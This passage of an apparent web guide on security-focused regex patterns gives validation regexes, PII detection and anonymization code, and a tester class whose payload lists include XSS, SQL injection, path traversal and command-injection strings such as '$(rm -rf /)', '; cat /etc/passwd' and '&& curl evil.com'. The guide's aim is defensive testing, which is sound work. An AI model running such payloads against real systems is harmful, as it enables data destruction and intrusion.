+  filename: /^[a-zA-Z0-9._-]+\.[a-zA-Z0-9]{1,10}$/,
+  urlPath: /^\/(?:[a-zA-Z0-9._~!$&'()*+,;=:@-]+\/)*[a-zA-Z0-9._~!$&'()*+,;=:@-]*$/,
+  
+  // Financial patterns
+  creditCard: {
+    visa: /^4[0-9]{12}(?:[0-9]{3})?$/,
+    mastercard: /^5[1-5][0-9]{14}$/,
+    amex: /^3[47][0-9]{13}$/,
+    discover: /^6(?:011|5[0-9]{2})[0-9]{12}$/
+  },
+  
+  // Network security
+  ipv4: /^(?:(?:25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)\.){3}(?:25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)$/,
+  ipv6: /^(?:[0-9a-fA-F]{1,4}:){7}[0-9a-fA-F]{1,4}$/,
+  macAddress: /^([0-9A-Fa-f]{2}[:-]){5}([0-9A-Fa-f]{2})$/,
+  
+  // Date and time (ISO 8601)
+  isoDateTime: /^\d{4}-\d{2}-\d{2}T\d{2}:\d{2}:\d{2}(?:\.\d{3})?(?:Z|[+-]\d{2}:\d{2})$/,
+  isoDate: /^\d{4}-\d{2}-\d{2}$/,
+  
+  // Security headers
+  cspDirective: /^[a-z-]+\s+[\w\s'":.\/-]+$/i,
+  bearerToken: /^Bearer\s+[A-Za-z0-9\-._~+\/]+=*$/
+};
+
+// Validation functions using secure patterns
+class SecureValidation {
+  static validate(type, input) {
+    const pattern = SecurePatterns[type];
+    
+    if (!pattern) {
+      throw new Error(`Unknown validation type: ${type}`);
+    }
+    
+    const isValid = pattern.test(input);
+    
+    return {
+      valid: isValid,
+      input: input,
+      type: type,
+      sanitized: isValid ? input.trim() : null
+    };
+  }
+  
+  static validateMultiple(validations) {
+    const results = {};
+    let allValid = true;
+    
+    for (const [key, {type, value}] of Object.entries(validations)) {
+      const result = this.validate(type, value);
+      results[key] = result;
+      
+      if (!result.valid) {
+        allValid = false;
+      }
+    }
+    
+    return {
+      allValid,
+      results
+    };
+  }
+}</code></pre>
+
+<h2 id="security-testing">Security Testing and Validation</h2>
+
+<h3>Automated Security Testing</h3>
+<pre><code>class SecurityTester {
+  constructor() {
+    this.testPayloads = {
+      xss: [
+        '<script>alert(1)</script>',
+        'javascript:alert(1)',
+        'on error=alert(1)',
+        '<img src=x onerror=alert(1)>',
+        'data:text/html,<script>alert(1)</script>'
+      ],
+      
+      sqlInjection: [
+        "'; DROP TABLE users; --",
+        "' OR '1'='1",
+        'UNION SELECT * FROM admin',
+        '1; UPDATE users SET password = "hacked"',
+        "'; EXEC xp_cmdshell('dir'); --"
+      ],
+      
+      commandInjection: [
+        '; cat /etc/passwd',
+        '| whoami',
+        '$(rm -rf /)',
+        '`id`',
+        '&& curl evil.com'
+      ],
+      
+      pathTraversal: [
+        '../../../etc/passwd',
+        '..\\..\\..\\windows\\system32\\drivers\\etc\\hosts',
+        '%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd',
+        '....//....//....//etc//passwd'
+      ],
+      
+      redos: [
+        'a'.repeat(50) + 'X',
+        'ab'.repeat(25) + 'X',
+        '((a+)+)+X',
+        '(a|a)*X'
+      ]
+    };
+  }
+  
+  // Test validation function against attack payloads
+  testValidationFunction(validationFn, type = 'all') {
+    const results = {
+      passed: 0,
+      failed: 0,
+      errors: 0,
+      details: []
+    };
+    
+    const payloadsToTest = type === 'all' ? 
+      Object.values(this.testPayloads).flat() : 
+      this.testPayloads[type] || [];
+    
+    payloadsToTest.forEach(payload => {
+      try {
+        const result = validationFn(payload);
+        
+        // Security validation should reject malicious payloads
+        if (result === false || 
+            (typeof result === 'object' && result.valid === false)) {
+          results.passed++;
+          results.details.push({
+            payload: payload.substring(0, 50) + '...',
+            result: 'BLOCKED',
+            status: 'PASS'
+          });
+        } else {
+          results.failed++;
+          results.details.push({
+            payload: payload.substring(0, 50) + '...',
+            result: 'ALLOWED',
+            status: 'FAIL - SECURITY VULNERABILITY'
+          });
+        }
+      } catch (error) {
+        results.errors++;
+        results.details.push({
+          payload: payload.substring(0, 50) + '...',
+          result: `ERROR: ${error.message}`,
+          status: 'ERROR'
+        });
+      }
+    });
+    
+    return results;
+  }
+  
+  // Performance test for ReDoS
+  testReDoSVulnerability(pattern, timeout = 1000) {
+    const testInputs = this.testPayloads.redos;
+    const results = [];
+    
+    testInputs.forEach(input => {
+      const start = performance.now();
+      
+      try {
+        const regex = new RegExp(pattern);
+        
+        // Set timeout for test
+        const timeoutId = setTimeout(() => {
+          throw new Error('Timeout - possible ReDoS vulnerability');
+        }, timeout);
+        
+        const result = regex.test(input);
+        clearTimeout(timeoutId);
+        
+        const duration = performance.now() - start;
+        
+        results.push({
+          input: input.substring(0, 30) + '...',
+          duration: Math.round(duration),
+          result,
+          vulnerable: duration > (timeout * 0.8)
+        });
+        
+      } catch (error) {
+        results.push({
+          input: input.substring(0, 30) + '...',
+          duration: '>timeout',
+          error: error.message,
+          vulnerable: true
+        });
+      }
+    });
+    
+    return results;
+  }
+  
+  // Generate security test report
+  generateSecurityReport(validationFunctions) {
+    const report = {
+      timestamp: new Date().toISOString(),
+      summary: {
+        totalTests: 0,
+        passed: 0,
+        failed: 0,
+        errors: 0
+      },
+      functions: {}
+    };
+    
+    for (const [name, fn] of Object.entries(validationFunctions)) {
+      const testResult = this.testValidationFunction(fn);
+      report.functions[name] = testResult;
+      
+      report.summary.totalTests += 
+        testResult.passed + testResult.failed + testResult.errors;
+      report.summary.passed += testResult.passed;
+      report.summary.failed += testResult.failed;
+      report.summary.errors += testResult.errors;
+    }
+    
+    report.summary.passRate = 
+      (report.summary.passed / report.summary.totalTests * 100).toFixed(2);
+    
+    return report;
+  }
+}
+
+// Usage example
+const tester = new SecurityTester();
+
+// Test email validation function
+const emailValidator = (email) => {
+  return /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/.test(email);
+};
+
+const securityResults = tester.testValidationFunction(emailValidator, 'xss');
+console.log('Security test results:', securityResults);</code></pre>
+
+<h2 id="compliance-patterns">Compliance and Privacy Patterns</h2>
+
+<h3>Data Privacy Patterns</h3>
+<pre><code>class PrivacyCompliance {
+  // Detect PII (Personally Identifiable Information)
+  static detectPII(text) {
+    const piiPatterns = {
+      ssn: /\b\d{3}-\d{2}-\d{4}\b|\b\d{9}\b/g,
+      creditCard: /\b(?:4[0-9]{12}(?:[0-9]{3})?|5[1-5][0-9]{14}|3[47][0-9]{13}|6(?:011|5[0-9]{2})[0-9]{12})\b/g,
+      phone: /\b\(?\d{3}\)?[-\s.]?\d{3}[-\s.]?\d{4}\b/g,
+      email: /\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Z|a-z]{2,}\b/g,
+      ipAddress: /\b(?:\d{1,3}\.){3}\d{1,3}\b/g,
+      passport: /\b[A-Z]{1,2}\d{6,9}\b/g
+    };
+    
+    const findings = {};
+    
+    for (const [type, pattern] of Object.entries(piiPatterns)) {
+      const matches = text.match(pattern) || [];
+      if (matches.length > 0) {
+        findings[type] = matches;
+      }
+    }
+    
+    return findings;
+  }
+  
+  // GDPR compliance - validate data processing consent
+  static validateGDPRConsent(consentData) {
+    const requiredFields = {
+      timestamp: /^\d{4}-\d{2}-\d{2}T\d{2}:\d{2}:\d{2}(?:\.\d{3})?Z$/,
+      userId: /^[a-zA-Z0-9_-]{1,50}$/,
+      consentType: /^(marketing|analytics|functional|necessary)$/,
+      ipAddress: /^(?:(?:25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)\.){3}(?:25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)$/,
+      userAgent: /^.{1,500}$/
+    };
+    
+    const validation = {};
+    
+    for (const [field, pattern] of Object.entries(requiredFields)) {
+      const value = consentData[field];
+      validation[field] = {
+        present: !!value,
+        valid: value ? pattern.test(value) : false
+      };
+    }
+    
+    const allValid = Object.values(validation)
+      .every(v => v.present && v.valid);
+    
+    return {
+      valid: allValid,
+      fields: validation
+    };
+  }
+  
+  // Data anonymization patterns
+  static anonymizeData(text) {
+    const anonymizationRules = {
+      email: {
+        pattern: /\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Z|a-z]{2,}\b/g,
+        replacement: '[EMAIL-REDACTED]'
+      },
+      phone: {
+        pattern: /\b\(?\d{3}\)?[-\s.]?\d{3}[-\s.]?\d{4}\b/g,
+        replacement: '[PHONE-REDACTED]'
+      },
+      ssn: {
+        pattern: /\b\d{3}-\d{2}-\d{4}\b/g,
+        replacement: '[SSN-REDACTED]'
+      },
+      creditCard: {
+        pattern: /\b(?:4[0-9]{12}(?:[0-9]{3})?|5[1-5][0-9]{14}|3[47][0-9]{13}|6(?:011|5[0-9]{2})[0-9]{12})\b/g,
+        replacement: '[CARD-REDACTED]'
+      },
+      ipAddress: {
+        pattern: /\b(?:\d{1,3}\.){3}\d{1,3}\b/g,
+        replacement: '[IP-REDACTED]'
+      }
+    };
+    
+    let anonymized = text;
+    
+    for (const [type, rule] of Object.entries(anonymizationRules)) {
+      anonymized = anonymized.replace(rule.pattern, rule.replacement);
+    }
+    
+    return anonymized;
+  }
+}</code></pre>
+
+<h2>Conclusion</h2>
+
+<p>Security-focused regex patterns are essential for modern web applications. Key principles to remember:</p>
+
+<ul>
+<li><strong>Defense in Depth:</strong> Use regex as part of a comprehensive security strategy</li>
+<li><strong>Whitelist Approach:</strong> Define what's allowed rather than what's forbidden</li>
+<li><strong>Input Sanitization:</strong> Always sanitize data before and after regex validation</li>
+<li><strong>Performance Security:</strong> Prevent ReDoS attacks through careful pattern design</li>
+<li><strong>Regular Testing:</strong> Continuously test patterns against known attack vectors</li>
+<li><strong>Compliance:</strong> Ensure patterns meet regulatory requirements for data protection</li>
+</ul>
+
+<p>Remember that regex alone cannot guarantee security. Always combine regex validation with other security measures including parameterized queries, output encoding, CSRF tokens, and proper authentication mechanisms.</p>
+
+<p>Stay updated with the latest security threats and adjust your regex patterns accordingly. Regular security audits and penetration testing should include validation of your regex patterns and their effectiveness against current attack vectors.</p></div></article></div></div></main><footer class="border-t border-border bg-muted/30 mt-20"><div class="container mx-auto px-4 py-12 max-w-7xl"><div class="grid md:grid-cols-4 gap-8 mb-8"><div><h3 class="font-bold mb-4">DevTools Network</h3><p class="text-sm text-muted-foreground">Production-ready tools and patterns for developers</p></div><div><h4 class="font-semibold mb-4">Quick Links</h4><ul class="space-y-2 text-sm"><li><a class="text-muted-foreground hover:text-foreground" href="/">Home</a></li><li><a class="text-muted-foreground hover:text-foreground" href="/categories/">Categories</a></li><li><a class="text-muted-foreground hover:text-foreground" href="/about/">About</a></li></ul></div><div class="md:col-span-2"><h4 class="font-semibold mb-4">Other Sites in Network</h4><div class="grid grid-cols-2 gap-2 text-sm"><a href="https://regexlibrary.io" class="text-muted-foreground hover:text-primary transition" target="_blank" rel="noopener noreferrer">RegexLibrary<!-- --> →</a><a href="https://clivault.dev" class="text-muted-foreground hover:text-primary transition" target="_blank" rel="noopener noreferrer">CLIVault<!-- --> →</a><a href="https://errorgraph.dev" class="text-muted-foreground hover:text-primary transition" target="_blank" rel="noopener noreferrer">ErrorGraph<!-- --> →</a><a href="https://configgraph.dev" class="text-muted-foreground hover:text-primary transition" target="_blank" rel="noopener noreferrer">ConfigGraph<!-- --> →</a><a href="https://sqlqueryhub.dev" class="text-muted-foreground hover:text-primary transition" target="_blank" rel="noopener noreferrer">SQLQueryHub<!-- --> →</a><a href="https://apicompass.dev" class="text-muted-foreground hover:text-primary transition" target="_blank" rel="noopener noreferrer">APICompass<!-- --> →</a></div></div></div><div class="pt-8 border-t border-border text-center text-sm text-muted-foreground"><p>© <!-- -->2025<!-- --> DevTools Network. All rights reserved.</p></div></div></footer><footer class="bg-muted border-t mt-20"><div class="container mx-auto px-4 py-12"><div class="grid md:grid-cols-4 gap-8"><div><h3 class="font-bold mb-4">Regex Library</h3><ul class="space-y-2 text-sm"><li><a href="/patterns" class="text-muted-foreground hover:text-foreground">Browse Patterns</a></li><li><a href="/categories" class="text-muted-foreground hover:text-foreground">Categories</a></li><li><a href="/languages" class="text-muted-foreground hover:text-foreground">Languages</a></li><li><a href="/dashboard" class="text-muted-foreground hover:text-foreground">Your Dashboard</a></li><li><a href="/contributors" class="text-muted-foreground hover:text-foreground">Contributors</a></li></ul></div><div><h3 class="font-bold mb-4">DevTools Network</h3><ul class="space-y-2 text-sm"><li><a href="https://cli-vault.pages.dev" class="text-muted-foreground hover:text-foreground">CLI Vault</a></li><li><a href="https://error-graph.pages.dev" class="text-muted-foreground hover:text-foreground">Error Graph</a></li><li><a href="https://api-compass.pages.dev" class="text-muted-foreground hover:text-foreground">API Compass</a></li><li><a href="https://sql-query-hub.pages.dev" class="text-muted-foreground hover:text-foreground">SQL Query Hub</a></li></ul></div><div><h3 class="font-bold mb-4">Resources</h3><ul class="space-y-2 text-sm"><li><a href="/quality" class="text-muted-foreground hover:text-foreground">Quality &amp; Validation</a></li><li><a href="/guides" class="text-muted-foreground hover:text-foreground">Guides</a></li><li><a href="/api" class="text-muted-foreground hover:text-foreground">API Documentation</a></li><li><a href="/changelog" class="text-muted-foreground hover:text-foreground">Changelog</a></li><li><a href="/status" class="text-muted-foreground hover:text-foreground">Status Page</a></li></ul></div><div><h3 class="font-bold mb-4">Community</h3><ul class="space-y-2 text-sm"><li><a href="/discord" class="text-muted-foreground hover:text-foreground">Discord (12k members)</a></li><li><a href="/github" class="text-muted-foreground hover:text-foreground">GitHub</a></li><li><a href="/newsletter" class="text-muted-foreground hover:text-foreground">Newsletter</a></li><li><a href="/contribute" class="text-muted-foreground hover:text-foreground">Contribute</a></li></ul></div></div><div class="border-t mt-8 pt-8 flex justify-between items-center text-sm text-muted-foreground"><div>© 2024 DevTools Network. Used by 47k+ developers worldwide.</div><div class="flex gap-4"><a href="/privacy">Privacy</a><a href="/terms">Terms</a><a href="/security">Security</a></div></div></div></footer><div class="fixed bottom-4 right-4 z-50 flex flex-col gap-2 max-w-sm"></div><script src="/_next/static/chunks/webpack-61a67e390bb86992.js" async=""></script><script>(self.__next_f=self.__next_f||[]).push([0]);self.__next_f.push([2,null])</script><script>self.__next_f.push([1,"1:HL[\"/_next/static/media/558ca1a6aa3cb55e-s.p.woff2\",\"font\",{\"crossOrigin\":\"\",\"type\":\"font/woff2\"}]\n2:HL[\"/_next/static/media/e4af272ccee01ff0-s.p.woff2\",\"font\",{\"crossOrigin\":\"\",\"type\":\"font/woff2\"}]\n3:HL[\"/_next/static/css/bffd2f723d6d5889.css\",\"style\"]\n"])</script><script>self.__next_f.push([1,"4:I[8614,[],\"\"]\n7:I[8074,[],\"\"]\n9:I[8191,[],\"\"]\na:I[518,[\"749\",\"static/chunks/749-27f6405845e9b0aa.js\",\"235\",\"static/chunks/235-cb99f9ac1617a058.js\",\"95\",\"static/chunks/95-ca63cff632cefcce.js\",\"185\",\"static/chunks/app/layout-f1fb92131ff7375c.js\"],\"AnalyticsProvider\"]\nb:I[8742,[\"749\",\"static/chunks/749-27f6405845e9b0aa.js\",\"235\",\"static/chunks/235-cb99f9ac1617a058.js\",\"95\",\"static/chunks/95-ca63cff632cefcce.js\",\"185\",\"static/chunks/app/layout-f1fb92131ff7375c.js\"],\"ToastProvider\"]\nc:I[8549,[\"749\",\"static/chunks/749-27f6405845e9b0aa.js\",\"235\",\"static/chunks/235-cb99f9ac1617a058.js\",\"95\",\"static/chunks/95-ca63cff632cefcce.js\",\"185\",\"static/chunks/app/layout-f1fb92131ff7375c.js\"],\"Header\"]\nd:I[7389,[\"749\",\"static/chunks/749-27f6405845e9b0aa.js\",\"235\",\"static/chunks/235-cb99f9ac1617a058.js\",\"593\",\"static/chunks/593-d1e69e0c3fa4d454.js\",\"931\",\"static/chunks/app/page-7d639bce45f2fd2a.js\"],\"SearchBar\"]\ne:I[6235,[\"749\",\"static/chunks/749-27f6405845e9b0aa.js\",\"235\",\"static/chunks/235-cb99f9ac1617a058.js\",\"906\",\"static/chunks/app/guides/page-11a0d155ffc6c478.js\"],\"\"]\nf:I[9538,[\"749\",\"static/chunks/749-27f6405845e9b0aa.js\",\"235\",\"static/chunks/235-cb99f9ac1617a058.js\",\"906\",\"static/chunks/app/guides/page-11a0d155ffc6c478.js\"],\"Button\"]\n11:I[4993,[],\"\"]\n8:[\"slug\",\"security-regex-patterns\",\"d\"]\n12:[]\n"])</script><script>self.__next_f.push([1,"0:[\"$\",\"$L4\",null,{\"buildId\":\"YedDdIyG5Honlcu_gUn27\",\"assetPrefix\":\"\",\"urlParts\":[\"\",\"guides\",\"security-regex-patterns\",\"\"],\"initialTree\":[\"\",{\"children\":[\"guides\",{\"children\":[[\"slug\",\"security-regex-patterns\",\"d\"],{\"children\":[\"__PAGE__?{\\\"slug\\\":\\\"security-regex-patterns\\\"}\",{}]}]}]},\"$undefined\",\"$undefined\",true],\"initialSeedData\":[\"\",{\"children\":[\"guides\",{\"children\":[[\"slug\",\"security-regex-patterns\",\"d\"],{\"children\":[\"__PAGE__\",{},[[\"$L5\",\"$L6\",null],null],null]},[null,[\"$\",\"$L7\",null,{\"parallelRouterKey\":\"children\",\"segmentPath\":[\"children\",\"guides\",\"children\",\"$8\",\"children\"],\"error\":\"$undefined\",\"errorStyles\":\"$undefined\",\"errorScripts\":\"$undefined\",\"template\":[\"$\",\"$L9\",null,{}],\"templateStyles\":\"$undefined\",\"templateScripts\":\"$undefined\",\"notFound\":\"$undefined\",\"notFoundStyles\":\"$undefined\"}]],null]},[null,[\"$\",\"$L7\",null,{\"parallelRouterKey\":\"children\",\"segmentPath\":[\"children\",\"guides\",\"children\"],\"error\":\"$undefined\",\"errorStyles\":\"$undefined\",\"errorScripts\":\"$undefined\",\"template\":[\"$\",\"$L9\",null,{}],\"templateStyles\":\"$undefined\",\"templateScripts\":\"$undefined\",\"notFound\":\"$undefined\",\"notFoundStyles\":\"$undefined\"}]],null]},[[[[\"$\",\"link\",\"0\",{\"rel\":\"stylesheet\",\"href\":\"/_next/static/css/bffd2f723d6d5889.css\",\"precedence\":\"next\",\"crossOrigin\":\"$undefined\"}]],[\"$\",\"html\",null,{\"lang\":\"en\",\"className\":\"__variable_37ef13 __variable_6d24ac\",\"suppressHydrationWarning\":true,\"children\":[\"$\",\"body\",null,{\"className\":\"font-sans antialiased bg-background text-foreground\",\"children\":[\"$\",\"$La\",null,{\"children\":[\"$\",\"$Lb\",null,{\"children\":[[\"$\",\"div\",null,{\"className\":\"bg-muted border-b\",\"children\":[\"$\",\"div\",null,{\"className\":\"container mx-auto px-4\",\"children\":[\"$\",\"div\",null,{\"className\":\"flex items-center justify-between h-10 text-sm\",\"children\":[[\"$\",\"div\",null,{\"className\":\"flex items-center gap-6\",\"children\":[[\"$\",\"span\",null,{\"className\":\"text-muted-foreground\",\"children\":\"DevTools Network:\"}],[\"$\",\"a\",null,{\"href\":\"https://regex-library.pages.dev\",\"className\":\"text-primary font-medium\",\"children\":\"Regex Library\"}],[\"$\",\"a\",null,{\"href\":\"https://cli-vault.pages.dev\",\"className\":\"hover:text-primary\",\"children\":\"CLI Vault\"}],[\"$\",\"a\",null,{\"href\":\"https://error-graph.pages.dev\",\"className\":\"hover:text-primary\",\"children\":\"Error Graph\"}],[\"$\",\"a\",null,{\"href\":\"https://api-compass.pages.dev\",\"className\":\"hover:text-primary\",\"children\":\"API Compass\"}],[\"$\",\"span\",null,{\"className\":\"text-muted-foreground\",\"children\":\"+5 more\"}]]}],[\"$\",\"div\",null,{\"className\":\"flex items-center gap-4\",\"children\":[\"$\",\"span\",null,{\"className\":\"text-muted-foreground\",\"children\":\"Last updated: 3 min ago\"}]}]]}]}]}],[\"$\",\"$Lc\",null,{\"siteName\":\"RegexLibrary\",\"tagline\":\"Battle-tested regex patterns\"}],[\"$\",\"main\",null,{\"className\":\"min-h-screen\",\"children\":[\"$\",\"$L7\",null,{\"parallelRouterKey\":\"children\",\"segmentPath\":[\"children\"],\"error\":\"$undefined\",\"errorStyles\":\"$undefined\",\"errorScripts\":\"$undefined\",\"template\":[\"$\",\"$L9\",null,{}],\"templateStyles\":\"$undefined\",\"templateScripts\":\"$undefined\",\"notFound\":[\"$\",\"div\",null,{\"className\":\"min-h-screen bg-background\",\"children\":[\"$\",\"div\",null,{\"className\":\"container mx-auto px-4 py-16 max-w-4xl\",\"children\":[[\"$\",\"div\",null,{\"className\":\"text-center mb-12\",\"children\":[[\"$\",\"div\",null,{\"className\":\"text-6xl mb-6\",\"children\":\"🔍\"}],[\"$\",\"h1\",null,{\"className\":\"text-4xl font-bold mb-4\",\"children\":\"Pattern Not Deployed\"}],[\"$\",\"p\",null,{\"className\":\"text-xl text-muted-foreground mb-6 max-w-2xl mx-auto\",\"children\":\"This pattern exists in our library but isn't included in the current static deployment. We're working with platform constraints while serving 9,400+ patterns.\"}],[\"$\",\"div\",null,{\"className\":\"bg-blue-50 border border-blue-200 rounded-lg p-4 mb-8 text-left max-w-2xl mx-auto\",\"children\":[[\"$\",\"h3\",null,{\"className\":\"font-semibold text-blue-900 mb-2\",\"children\":\"What happened?\"}],[\"$\",\"p\",null,{\"className\":\"text-blue-800 text-sm\",\"children\":\"Due to Cloudflare Pages' 20,000 file limit, we deploy a curated subset of our 38,531+ patterns. This pattern exists but wasn't included in the current deployment batch.\"}]]}]]}],[\"$\",\"div\",null,{\"className\":\"mb-12\",\"children\":[[\"$\",\"h2\",null,{\"className\":\"text-2xl font-semibold mb-4 text-center\",\"children\":\"Search for Available Patterns\"}],[\"$\",\"$Ld\",null,{}]]}],[\"$\",\"div\",null,{\"className\":\"mb-12\",\"children\":[[\"$\",\"h2\",null,{\"className\":\"text-2xl font-semibold mb-6 text-center\",\"children\":\"Try These Popular Patterns\"}],[\"$\",\"div\",null,{\"className\":\"grid md:grid-cols-2 gap-4\",\"children\":[[\"$\",\"$Le\",\"access-token-check-security\",{\"href\":\"/access-token-check-security\",\"className\":\"block p-4 border border-border rounded-lg hover:border-primary/50 hover:shadow-md transition-all bg-card\",\"children\":[[\"$\",\"h3\",null,{\"className\":\"font-medium text-primary hover:underline\",\"children\":\"Access Token Security Validation\"}],[\"$\",\"p\",null,{\"className\":\"text-sm text-muted-foreground mt-1\",\"children\":[\"/\",\"access-token-check-security\"]}]]}],[\"$\",\"$Le\",\"email-validation-basic\",{\"href\":\"/email-validation-basic\",\"className\":\"block p-4 border border-border rounded-lg hover:border-primary/50 hover:shadow-md transition-all bg-card\",\"children\":[[\"$\",\"h3\",null,{\"className\":\"font-medium text-primary hover:underline\",\"children\":\"Email Validation Basic\"}],[\"$\",\"p\",null,{\"className\":\"text-sm text-muted-foreground mt-1\",\"children\":[\"/\",\"email-validation-basic\"]}]]}],[\"$\",\"$Le\",\"phone-number-validation\",{\"href\":\"/phone-number-validation\",\"className\":\"block p-4 border border-border rounded-lg hover:border-primary/50 hover:shadow-md transition-all bg-card\",\"children\":[[\"$\",\"h3\",null,{\"className\":\"font-medium text-primary hover:underline\",\"children\":\"Phone Number Validation\"}],[\"$\",\"p\",null,{\"className\":\"text-sm text-muted-foreground mt-1\",\"children\":[\"/\",\"phone-number-validation\"]}]]}],[\"$\",\"$Le\",\"url-validation\",{\"href\":\"/url-validation\",\"className\":\"block p-4 border border-border rounded-lg hover:border-primary/50 hover:shadow-md transition-all bg-card\",\"children\":[[\"$\",\"h3\",null,{\"className\":\"font-medium text-primary hover:underline\",\"children\":\"URL Validation\"}],[\"$\",\"p\",null,{\"className\":\"text-sm text-muted-foreground mt-1\",\"children\":[\"/\",\"url-validation\"]}]]}],[\"$\",\"$Le\",\"password-strength\",{\"href\":\"/password-strength\",\"className\":\"block p-4 border border-border rounded-lg hover:border-primary/50 hover:shadow-md transition-all bg-card\",\"children\":[[\"$\",\"h3\",null,{\"className\":\"font-medium text-primary hover:underline\",\"children\":\"Password Strength Check\"}],[\"$\",\"p\",null,{\"className\":\"text-sm text-muted-foreground mt-1\",\"children\":[\"/\",\"password-strength\"]}]]}],[\"$\",\"$Le\",\"api-key-validation\",{\"href\":\"/api-key-validation\",\"className\":\"block p-4 border border-border rounded-lg hover:border-primary/50 hover:shadow-md transition-all bg-card\",\"children\":[[\"$\",\"h3\",null,{\"className\":\"font-medium text-primary hover:underline\",\"children\":\"API Key Validation\"}],[\"$\",\"p\",null,{\"className\":\"text-sm text-muted-foreground mt-1\",\"children\":[\"/\",\"api-key-validation\"]}]]}]]}]]}],[\"$\",\"div\",null,{\"className\":\"text-center space-y-4\",\"children\":[[\"$\",\"div\",null,{\"className\":\"flex flex-col sm:flex-row gap-4 justify-center\",\"children\":[[\"$\",\"$Lf\",null,{\"asChild\":true,\"children\":[\"$\",\"$Le\",null,{\"href\":\"/patterns\",\"children\":\"Browse All Available Patterns\"}]}],[\"$\",\"$Lf\",null,{\"variant\":\"outline\",\"asChild\":true,\"children\":[\"$\",\"$Le\",null,{\"href\":\"/categories\",\"children\":\"Browse by Category\"}]}]]}],[\"$\",\"div\",null,{\"className\":\"pt-4\",\"children\":[\"$\",\"$Lf\",null,{\"variant\":\"ghost\",\"asChild\":true,\"children\":[\"$\",\"$Le\",null,{\"href\":\"/\",\"children\":\"← Back to Homepage\"}]}]}]]}],[\"$\",\"div\",null,{\"className\":\"mt-16 p-6 bg-muted rounded-lg\",\"children\":[[\"$\",\"h3\",null,{\"className\":\"font-semibold mb-3\",\"children\":\"Need this specific pattern?\"}],[\"$\",\"p\",null,{\"className\":\"text-muted-foreground text-sm mb-4\",\"children\":\"We're continuously expanding our deployed patterns. This pattern may be included in future deployments, or you can check our GitHub repository for the pattern file.\"}],[\"$\",\"div\",null,{\"className\":\"flex flex-wrap gap-2\",\"children\":[[\"$\",\"$Lf\",null,{\"size\":\"sm\",\"variant\":\"outline\",\"asChild\":true,\"children\":[\"$\",\"$Le\",null,{\"href\":\"/categories\",\"children\":\"Browse Categories\"}]}],[\"$\",\"$Lf\",null,{\"size\":\"sm\",\"variant\":\"outline\",\"asChild\":true,\"children\":[\"$\",\"$Le\",null,{\"href\":\"/guides\",\"children\":\"View Guides\"}]}]]}]]}]]}]}],\"notFoundStyles\":[]}]}],[\"$\",\"footer\",null,{\"className\":\"border-t border-border bg-muted/30 mt-20\",\"children\":[\"$\",\"div\",null,{\"className\":\"container mx-auto px-4 py-12 max-w-7xl\",\"children\":[[\"$\",\"div\",null,{\"className\":\"grid md:grid-cols-4 gap-8 mb-8\",\"children\":[[\"$\",\"div\",null,{\"children\":[[\"$\",\"h3\",null,{\"className\":\"font-bold mb-4\",\"children\":\"DevTools Network\"}],[\"$\",\"p\",null,{\"className\":\"text-sm text-muted-foreground\",\"children\":\"Production-ready tools and patterns for developers\"}]]}],[\"$\",\"div\",null,{\"children\":[[\"$\",\"h4\",null,{\"className\":\"font-semibold mb-4\",\"children\":\"Quick Links\"}],[\"$\",\"ul\",null,{\"className\":\"space-y-2 text-sm\",\"children\":[[\"$\",\"li\",null,{\"children\":[\"$\",\"$Le\",null,{\"href\":\"/\",\"className\":\"text-muted-foreground hover:text-foreground\",\"children\":\"Home\"}]}],[\"$\",\"li\",null,{\"children\":[\"$\",\"$Le\",null,{\"href\":\"/categories\",\"className\":\"text-muted-foreground hover:text-foreground\",\"children\":\"Categories\"}]}],[\"$\",\"li\",null,{\"children\":[\"$\",\"$Le\",null,{\"href\":\"/about\",\"className\":\"text-muted-foreground hover:text-foreground\",\"children\":\"About\"}]}]]}]]}],[\"$\",\"div\",null,{\"className\":\"md:col-span-2\",\"children\":[[\"$\",\"h4\",null,{\"className\":\"font-semibold mb-4\",\"children\":\"Other Sites in Network\"}],[\"$\",\"div\",null,{\"className\":\"grid grid-cols-2 gap-2 text-sm\",\"children\":[[\"$\",\"a\",\"https://regexlibrary.io\",{\"href\":\"https://regexlibrary.io\",\"className\":\"text-muted-foreground hover:text-primary transition\",\"target\":\"_blank\",\"rel\":\"noopener noreferrer\",\"children\":[\"RegexLibrary\",\" →\"]}],[\"$\",\"a\",\"https://clivault.dev\",{\"href\":\"https://clivault.dev\",\"className\":\"text-muted-foreground hover:text-primary transition\",\"target\":\"_blank\",\"rel\":\"noopener noreferrer\",\"children\":[\"CLIVault\",\" →\"]}],[\"$\",\"a\",\"https://errorgraph.dev\",{\"href\":\"https://errorgraph.dev\",\"className\":\"text-muted-foreground hover:text-primary transition\",\"target\":\"_blank\",\"rel\":\"noopener noreferrer\",\"children\":[\"ErrorGraph\",\" →\"]}],[\"$\",\"a\",\"https://configgraph.dev\",{\"href\":\"https://configgraph.dev\",\"className\":\"text-muted-foreground hover:text-primary transition\",\"target\":\"_blank\",\"rel\":\"noopener noreferrer\",\"children\":[\"ConfigGraph\",\" →\"]}],[\"$\",\"a\",\"https://sqlqueryhub.dev\",{\"href\":\"https://sqlqueryhub.dev\",\"className\":\"text-muted-foreground hover:text-primary transition\",\"target\":\"_blank\",\"rel\":\"noopener noreferrer\",\"children\":[\"SQLQueryHub\",\" →\"]}],[\"$\",\"a\",\"https://apicompass.dev\",{\"href\":\"https://apicompass.dev\",\"className\":\"text-muted-foreground hover:text-primary transition\",\"target\":\"_blank\",\"rel\":\"noopener noreferrer\",\"children\":[\"APICompass\",\" →\"]}]]}]]}]]}],[\"$\",\"div\",null,{\"className\":\"pt-8 border-t border-border text-center text-sm text-muted-foreground\",\"children\":[\"$\",\"p\",null,{\"children\":[\"© \",2025,\" DevTools Network. All rights reserved.\"]}]}]]}]}],[\"$\",\"footer\",null,{\"className\":\"bg-muted border-t mt-20\",\"children\":[\"$\",\"div\",null,{\"className\":\"container mx-auto px-4 py-12\",\"children\":[[\"$\",\"div\",null,{\"className\":\"grid md:grid-cols-4 